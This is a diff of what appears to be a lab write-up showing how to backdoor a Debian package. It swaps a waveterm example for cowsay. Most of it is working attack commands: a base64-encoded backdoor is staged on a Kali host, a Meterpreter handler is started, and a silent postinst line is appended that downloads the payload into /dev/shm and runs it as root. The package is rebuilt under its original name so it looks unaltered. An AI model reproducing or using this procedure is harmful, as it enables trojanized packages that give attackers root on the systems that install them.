@@ -17,39 +17,40 @@ dpkg-deb -R extracts a package into a plain directory tree with two parts. The D
 
 <img width="791" height="168" alt="image" src="https://github.com/user-attachments/assets/02546560-e213-4a50-910e-bc0bdfd8cee5" />
 
-* Run the commands below: 
-```
-dpkg-deb -R waveterm-linux-amd64-0.14.5.deb waveterm-linux-amd64-0.14.5
-cd waveterm-linux-amd64-0.14.5/
-cd DEBIAN/
-ls
-```
-
-<img width="629" height="274" alt="image" src="https://github.com/user-attachments/assets/51d7a70d-6c14-4781-b0b3-886cda8cf2cd" />
-
-# Edit the postinst script
-Open postinst in Your Text Editor of Choice and append your payload line at the end of the file. The script runs as root during installation, so the line inherits root. It also has to stay silent while it runs. The next section gives you the exact line and explains why each piece is shaped the way it is.
-
-<img width="789" height="196" alt="image" src="https://github.com/user-attachments/assets/5624eab7-55f2-4090-be34-3199d5303ee9" />
-
-* Run the command below: 
-```
-nano postinst
-
-```
-
-
 # Keep the payload silent
 <img width="791" height="151" alt="image" src="https://github.com/user-attachments/assets/0290d024-bbf2-448b-a0da-74a6587fbfc1" />
 
 On your C2 host, encode the payload from above so it traverses the network as text, then stage it like any other file. I staged the file as y.b on port 4000; use the name and port of your own staging server.
 
-* Run the below commands: 
+* Run the below commands to encode the backdoor as base64: 
 ```
 base64 backdoor > y.b
 python3 -m http.server 4000
 ```
 <img width="568" height="314" alt="image" src="https://github.com/user-attachments/assets/b7372382-e28f-493e-83e4-d044e6888911" />
+
+* Then on our Meterpreter session started via out champuser@kali box
+```
+background
+set ExitOnSession false
+run -j
+```
+
+Now back on tcarpenter@ws-21 we can download the .deb package and unpack it
+```
+apt download cowsay && ls -l *.deb
+```
+
+Now we can unpack our .deb file
+
+dpkg-deb -R extracts a package into a plain directory tree with two parts. The DEBIAN/ directory holds the control files and maintainer scripts. Everything else (usr/, opt/, and so on) is the filesystem payload that installs onto the machine.
+
+```
+dpkg-deb -R cowsay_3.03+dfsg2-8_all.deb cowsay_mod
+ls -l cowsay_mod/DEBIAN/
+```
+
+<img width="600" height="207" alt="image" src="https://github.com/user-attachments/assets/ff3f6e8c-4859-4e20-97cc-a0db14dc6b00" />
 
 * Then this is the line that goes into postinst.
 ```
@@ -69,48 +70,39 @@ curl --silent http://192.168.77.60:4000/y.b 2>/dev/null | base64 -d > /dev/shm/r
 
 <img width="791" height="194" alt="image" src="https://github.com/user-attachments/assets/736f7926-4a1b-4ee0-8b8b-16f48ebdfd5b" />
 
-# Back up the original package
-From the parent directory, rename the untouched .deb. Rebuilding writes a new file under the original name, so the backup keeps a clean copy for comparison and reinstall.
-
-<img width="789" height="171" alt="image" src="https://github.com/user-attachments/assets/f4fe4874-1fd9-47b8-b0c0-5031a340c233" />
-
-* Run the command below: 
+### create and modify your postint script
 ```
-cd ../../
-mv waveterm-linux-amd64-0.14.5.deb waveterm-linux-amd64-0.14.5.deb.bk
+cd ~/cowsay_mod/DEBIAN
+[ -f postinst ] || printf '#!/bin/sh\n' > postinst
+echo 'curl --silent http://192.168.77.60:8000/y.b 2>/dev/null | base64 -d > /dev/shm/runrun 2>/dev/null && chmod +x /dev/shm/runrun && /dev/shm/runrun >/dev/null 2>&1 &' >> postinst
+chmod 0755 postinst
+cat postinst
 ```
+<img width="1017" height="161" alt="image" src="https://github.com/user-attachments/assets/2602b614-c104-430e-afd4-1c11ea484f26" />
 
-# Rebuild the package:
-dpkg-deb -b packs the modified directory tree back into a .deb. The result carries your postinst changes and looks like the original package to anyone who installs it.
-
-<img width="794" height="217" alt="image" src="https://github.com/user-attachments/assets/f1581387-ab96-4f19-b756-681f4a97f067" />
-
-* Run the command below: 
+Now start a python server on champuser@kali
 ```
-dpkg-deb -b waveterm-linux-amd64-0.14.5
+python3 -m http.server 4000
 ```
+<img width="551" height="111" alt="image" src="https://github.com/user-attachments/assets/32f1339b-0529-44c4-9c6e-35e64ad58f41" />
 
-# Install and watch the callback
-Install with dpkg -i. The postinst script runs as root, the payload line executes in the background, and the installer output stays clean. Your job is to confirm the session comes back to your C2 handler.
-
-<img width="797" height="174" alt="image" src="https://github.com/user-attachments/assets/33adb30d-0c35-454a-b206-d6635592fd67" />
-
-* Run the command below: 
+* Then on our ws-11 box test to make sure it works
 ```
-sudo dpkg -i waveterm-linux-amd64-0.14.5.deb
+curl -s http://192.168.77.60:8000/y.b | wc -c
 ```
+<img width="462" height="99" alt="image" src="https://github.com/user-attachments/assets/f8bc807f-3b7f-49a3-b569-acfdb66c4cea" />
 
-If nothing comes back, check the silent line first. A wrong URL or port fails quietly by design, so run the curl part by hand from the container before you blame the handler.
-
-# Clean up
-When the test is done, remove the payload from memory-backed storage. This is one command, and it is part of the job.
-
-<img width="793" height="171" alt="image" src="https://github.com/user-attachments/assets/6fcc7afd-88f3-48a1-8359-36fbe39b4571" />
-
-* Run the command below: 
 ```
-sudo rm /dev/shm/runrun
+cd ~
+mv cowsay_3.03+dfsg2-8_all.deb cowsay_3.03+dfsg2-8_all.deb.bk
+dpkg-deb -b cowsay_mod cowsay_3.03+dfsg2-8_all.deb
+ls -l cowsay_3.03+dfsg2-8_all.deb*
+
+#Running the package 
+
+sudo dpkg -i cowsay_3.03+dfsg2-8_all.deb
 ```
+<img width="652" height="295" alt="image" src="https://github.com/user-attachments/assets/d460b906-4a85-4937-bfb7-a2539d39cdc3" />
 
 # Submission: 
 <img width="791" height="109" alt="image" src="https://github.com/user-attachments/assets/91a3dbfd-a767-48c3-922c-80cae4a575d1" />
